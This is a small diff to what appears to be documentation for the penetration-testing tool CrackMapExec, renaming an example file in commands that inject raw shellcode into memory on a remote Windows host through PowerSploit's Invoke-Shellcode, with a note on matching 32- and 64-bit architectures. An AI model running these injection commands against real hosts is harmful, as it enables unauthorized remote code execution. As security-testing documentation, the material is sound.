@@ -1,8 +1,8 @@
 #Shellcode Injection
-CrackMapExec automates injecting shellcode in memory using PowerSploit's ```Invoke-Shellcode``` script, in the following example we're injecting raw shellcode located in the ```test.bin``` file:
+CrackMapExec automates injecting shellcode in memory using PowerSploit's ```Invoke-Shellcode``` script, in the following example we're injecting raw shellcode located in the ```shellcode.bin``` file:
 
 ```
-python crackmapexec.py 172.16.112.130 -u Administrator -p P@ssw0rd --inject shellcode --path ~/test.bin
+python crackmapexec.py 172.16.112.130 -u Administrator -p P@ssw0rd --inject shellcode --path ~/shellcode.bin
 ```
 #Dealing with System Architectures (Important! Please read!)
 CrackMapExec (or the underlying PowerSploit script for that matter) has no way of detecting if the architecture of the PowerShell process and the shellcode you're injecting match.
@@ -11,5 +11,5 @@ By default, on a 64-bit Windows system a 64-bit PowerShell process is created wh
 Example:
 
 ```
-python crackmapexec.py 172.16.112.130 -u Administrator -p P@ssw0rd --force-ps32 --inject shellcode --path ~/test.bin
+python crackmapexec.py 172.16.112.130 -u Administrator -p P@ssw0rd --force-ps32 --inject shellcode --path ~/shellcode.bin
 ```
